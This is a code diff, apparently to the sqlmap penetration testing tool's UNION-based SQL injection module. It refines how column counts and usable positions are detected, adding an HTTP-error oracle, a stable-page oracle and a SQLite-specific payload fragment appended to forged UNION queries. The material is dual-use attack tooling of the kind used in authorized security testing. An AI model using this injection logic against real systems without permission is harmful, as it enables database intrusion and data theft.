@@ -34,6 +34,7 @@ from lib.core.data import logger
 from lib.core.data import queries
 from lib.core.decorators import stackedmethod
 from lib.core.dicts import FROM_DUMMY_TABLE
+from lib.core.enums import DBMS
 from lib.core.enums import FUZZ_UNION_COLUMN
 from lib.core.enums import PAYLOAD
 from lib.core.settings import FUZZ_UNION_ERROR_REGEX
@@ -52,6 +53,7 @@ from lib.core.settings import UNION_STDEV_COEFF
 from lib.core.unescaper import unescaper
 from lib.request.comparison import comparison
 from lib.request.connect import Connect as Request
+from thirdparty.six.moves import http_client as _http_client
 
 def _findUnionCharCount(comment, place, parameter, value, prefix, suffix, where=PAYLOAD.WHERE.ORIGINAL):
     """
@@ -67,6 +69,7 @@ def _findUnionCharCount(comment, place, parameter, value, prefix, suffix, where=
             payload = agent.payload(newValue=query, place=place, parameter=parameter, where=where)
             page, headers, code = Request.queryPage(payload, place=place, content=True, raise404=False)
             errored = any(re.search(_, page or "", re.I) and not re.search(_, kb.pageTemplate or "", re.I) for _ in ("(warning|error):", "order (by|clause)", "unknown column", "failed"))
+            errored |= (code or 0) >= _http_client.BAD_REQUEST > (kb.originalCode or 0)
             return page, headers, code, errored
 
         lowCount = 1 if lowerCount is None else lowerCount
@@ -81,11 +84,17 @@ def _findUnionCharCount(comment, place, parameter, value, prefix, suffix, where=
         # otherwise make the response-similarity oracle reject a still-valid position.
         errorOracle = highErrored and not lowErrored
 
+        # Similarly, a stable page being changed only by an out-of-range position is a reliable sign too (e.g. generic
+        # error message inside of a large page), while such small change is below the sensitivity of the comparison engine
+        exactOracle = not errorOracle and kb.pageStable and where == PAYLOAD.WHERE.ORIGINAL and lowPage == kb.pageTemplate != highPage
+
         def _orderByValid(page, headers, code, errored):
             if re.search(r"data types cannot be compared or sorted", page or "", re.I):
                 return True
             if errored:
                 return False
+            if exactOracle:
+                return page == kb.pageTemplate
             return errorOracle or (not kb.heavilyDynamic and comparison(page, headers, code))
 
         def _orderByTest(cols):
@@ -246,9 +255,18 @@ def _unionPosition(comment, place, parameter, prefix, suffix, count, where=PAYLO
     # Unbiased approach for searching appropriate usable column
     random.shuffle(positions)
 
-    for charCount in (UNION_MIN_RESPONSE_CHARS << 2, UNION_MIN_RESPONSE_CHARS):
+    steps = [(UNION_MIN_RESPONSE_CHARS << 2, None), (UNION_MIN_RESPONSE_CHARS, None)]
+
+    # Note: generic concatenation (i.e. CONCAT()) is not supported on SQLite < 3.44
+    if not Backend.getIdentifiedDbms():
+        steps.append((UNION_MIN_RESPONSE_CHARS, DBMS.SQLITE))
+
+    for charCount, dbms in steps:
         if vector:
             break
+
+        if dbms:
+            Backend.forceDbms(dbms)
 
         # For each column of the table (# of NULL) perform a request using
         # the UNION ALL SELECT statement to test it the target URL is
@@ -259,6 +277,9 @@ def _unionPosition(comment, place, parameter, prefix, suffix, count, where=PAYLO
             phrase = ("%s%s%s" % (kb.chars.start, randQuery, kb.chars.stop)).lower()
             randQueryProcessed = agent.concatQuery("\'%s\'" % randQuery)
             randQueryUnescaped = unescaper.escape(randQueryProcessed)
+
+            if dbms:
+                randQueryUnescaped += "||SUBSTR(SQLITE_VERSION(),1,0)"  # Note: empty string on SQLite, error on others
 
             # Forge the union SQL injection request
             query = agent.forgeUnionQuery(randQueryUnescaped, position, count, comment, prefix, suffix, kb.uChar, where, collate=True)
@@ -314,6 +335,12 @@ def _unionPosition(comment, place, parameter, prefix, suffix, count, where=PAYLO
                     logger.warning(warnMsg)
                 else:
                     break
+
+        if dbms:
+            Backend.flushForcedDbms()
+
+            if vector:
+                Backend.setDbms(dbms)
 
     return validPayload, vector
 
